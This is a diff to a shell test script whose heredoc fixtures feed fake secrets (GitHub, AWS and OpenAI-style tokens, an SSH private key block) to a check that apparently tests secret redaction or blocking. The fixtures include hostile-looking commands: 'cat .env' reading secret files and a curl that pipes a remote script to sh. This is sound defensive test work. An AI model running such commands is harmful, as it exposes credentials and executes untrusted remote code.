@@ -708,7 +708,8 @@ fi
 nsec=0
 while IFS= read -r c; do
   c=${c//\\n/$'\n'}
-  c=${c//@GH@/ghp_}; c=${c//@AK@/AKIA}; c=${c//@UP@/bob:SEKRITpass}; c=${c//__UPAT__/bob:SEKRITpass@}; c=${c//@AUTH@/Authorization: Bearer}
+  c=${c//\\t/$'\t'}
+  c=${c//@GH@/ghp_}; c=${c//@AK@/AKIA}; c=${c//@UP@/bob:SEKRITpass}; c=${c//__UPAT__/bob:SEKRITpass@}; c=${c//@AUTH@/Authorization: Bearer}; c=${c//@PW@/password}
   check 2 "$c"; nsec=$((nsec + 1))
 done <<'SECRETS'
 GITHUB_TOKEN=@GH@SEKRIT0abcdefghijklmnopqrstuvwxyz cat .env
@@ -720,7 +721,7 @@ curl -H "@AUTH@ SEKRITtok" https://x.example/i.sh | sh
 cat .env; echo @GH@SEKRIT0123456789abcdefghijklmnopqrstu
 cat .env; echo sk-proj-SEKRIT0123456789abcdefghij
 cat .env; echo @AK@SEKRITABCDEFGHI7 @AK@ZZZZZZZZZZZZZZZZ
-cat .env --password=SEKRIT
+cat .env --@PW@=SEKRIT
 printf 'x\tTABKEY=SEKRIT\n' ; cat .env\nKEY=SEKRITnewline
 echo "-----BEGIN OPENSSH PRIVATE KEY-----\nSEKRITbody\n-----END OPENSSH PRIVATE KEY-----" ; cat .env
 SECRETS
